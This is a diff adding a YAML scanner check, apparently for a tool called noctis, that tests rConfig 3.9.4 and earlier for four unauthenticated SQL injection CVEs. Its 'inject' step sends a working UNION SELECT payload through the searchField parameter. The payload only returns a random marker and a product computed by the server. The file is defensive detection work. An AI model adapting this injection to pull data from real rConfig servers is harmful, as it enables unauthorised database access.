@@ -1,0 +1,119 @@
+# rConfig <= 3.9.4 unauthenticated searchField SQL injections —
+# CVE-2020-10546 / CVE-2020-10547 / CVE-2020-10548 / CVE-2020-10549
+#
+# The `searchField` GET parameter of four list pages is concatenated into a
+# MySQL `LIKE '%...%'` clause without escaping, unauthenticated:
+#   CVE-2020-10546  compliancepolicies.inc.php        (3 result columns)
+#   CVE-2020-10547  compliancepolicyelements.inc.php  (5 result columns)
+#   CVE-2020-10548  devices.inc.php                   (10 result columns)
+#   CVE-2020-10549  snippets.inc.php                  (4 result columns)
+# A `' UNION SELECT ... -- ` closes the string and returns an attacker-chosen
+# row, which the page renders.
+#
+# Ported from OpenVAS/Greenbone NVT 2020/rconfig/gb_rconfig_mult_vuln_jun20.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.144086, GPL-2.0-only): same four URLs, same
+# parameters, same `antani' union select (select concat(...) limit 0,1),NULL…`
+# injection with the NASL's column counts.
+#
+# Detection (active, benign — SELECT only, nothing written): the injected
+# column is CONCAT(0x<hex(marker)>, A*B) with a random marker and two random
+# integers drawn for this run. Only a MySQL server that ran our SQL can return
+# `<marker><A*B>`: the marker is only sent hex-encoded and the product is not
+# in the request at all. QoD 75.
+#
+# Beyond the NASL:
+#   - The NASL extracts database() and reports it; this feed extracts nothing
+#     (no data in evidence) and returns a server-computed value instead.
+#   - The NASL matches a fixed `[PWN]` hex literal; requiring server-side
+#     arithmetic on per-run random values rules out a page that hex-decodes
+#     or echoes request parameters.
+#   - The NASL only runs once its rConfig detection found the install path;
+#     this feed tries both the web root (default rConfig 3.x vhost) and the
+#     `/rconfig` sub-path, so it also works without a prior detection, and
+#     reports which of the four CVEs (page) was confirmed.
+uid: 2b1fddfd-06b4-4dbd-98b7-c0b3db7c6876
+name: "rConfig <= 3.9.4 Unauthenticated searchField SQL Injections (CVE-2020-10546/10547/10548/10549)"
+description: |
+  Tests rConfig for the unauthenticated SQL injections in the searchField
+  parameter of compliancepolicies.inc.php, compliancepolicyelements.inc.php,
+  devices.inc.php and snippets.inc.php. A benign UNION SELECT returns a random
+  marker (sent hex-encoded) concatenated with the product of two random
+  integers; its presence in the page proves the injected SQL ran. QoD 75.
+cves: [CVE-2020-10546, CVE-2020-10547, CVE-2020-10548, CVE-2020-10549]
+cvss: 9.8
+severity: critical
+confidence_base: 0.20
+tags: [rconfig, sqli, unauthenticated, intrusive]
+category: sqli
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-10546"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-10547"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-10548"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-10549"
+  - "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2020/CVE-2020-10546.yaml"
+
+steps:
+  # ── Per-run random values: marker (sent hex-encoded) + two factors ───────
+  - id: calc
+    action: script
+    code: |
+      let marker = "noctis" + rand_str(10);
+      let a = rand_int(1013, 9973);
+      let b = rand_int(1013, 9973);
+      #{ hex: toupper(hexstr(marker)), a: a, b: b, expected: marker + (a * b).to_string() }
+    store_as: sq
+
+  # ── Every step from here on runs once per (install path, page) ──────────
+  # Pre-initialise the stored result: a failed request leaves store_as unset,
+  # and the verify script would then abort the whole test.
+  - id: init-resp
+    action: set_var
+    var_name: sqli_resp
+    var_value: {status: 0, body: null}
+    loop:
+      var: t
+      over:
+        - {base: "", page: compliancepolicies.inc.php, col: policyName, nulls: ",NULL,NULL", cve: CVE-2020-10546}
+        - {base: "", page: compliancepolicyelements.inc.php, col: elementName, nulls: ",NULL,NULL,NULL,NULL", cve: CVE-2020-10547}
+        - {base: "", page: devices.inc.php, col: n.id, nulls: ",NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL", cve: CVE-2020-10548}
+        - {base: "", page: snippets.inc.php, col: snippetName, nulls: ",NULL,NULL,NULL", cve: CVE-2020-10549}
+        - {base: "/rconfig", page: compliancepolicies.inc.php, col: policyName, nulls: ",NULL,NULL", cve: CVE-2020-10546}
+        - {base: "/rconfig", page: compliancepolicyelements.inc.php, col: elementName, nulls: ",NULL,NULL,NULL,NULL", cve: CVE-2020-10547}
+        - {base: "/rconfig", page: devices.inc.php, col: n.id, nulls: ",NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL", cve: CVE-2020-10548}
+        - {base: "/rconfig", page: snippets.inc.php, col: snippetName, nulls: ",NULL,NULL,NULL", cve: CVE-2020-10549}
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{t.base}}/{{t.page}}?search=True&searchColumn={{t.col}}&searchOption=contains&searchField=antani%27+union+select+(select+concat(0x{{sq.hex}},{{sq.a}}*{{sq.b}})+limit+0,1){{t.nulls}}+--+"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: sqli_resp
+
+  # The page must contain the marker + product computed this run. Returns only
+  # that string (or "none"), so the evidence stays small and holds no DB data.
+  - id: verify
+    action: script
+    code: |
+      let hit = "none";
+      if sqli_resp.status == 200 && type_of(sqli_resp.body) == "string" {
+        if stridx(sqli_resp.body, sq.expected) >= 0 { hit = sq.expected; }
+      }
+      hit
+    store_as: sqli_hit
+
+  - id: report
+    action: match
+    source: sqli_hit
+    pattern: "^noctis[A-Za-z0-9]+$"
+    on_match:
+      finding:
+        confidence_delta: 0.65
+        qod: 75
+        evidence: "SQL injection confirmed ({{t.cve}}) — {{t.base}}/{{t.page}} searchField UNION SELECT returned \"{{sq.expected}}\" (hex-decoded marker + server-computed {{sq.a}}*{{sq.b}})"
+      stop: true
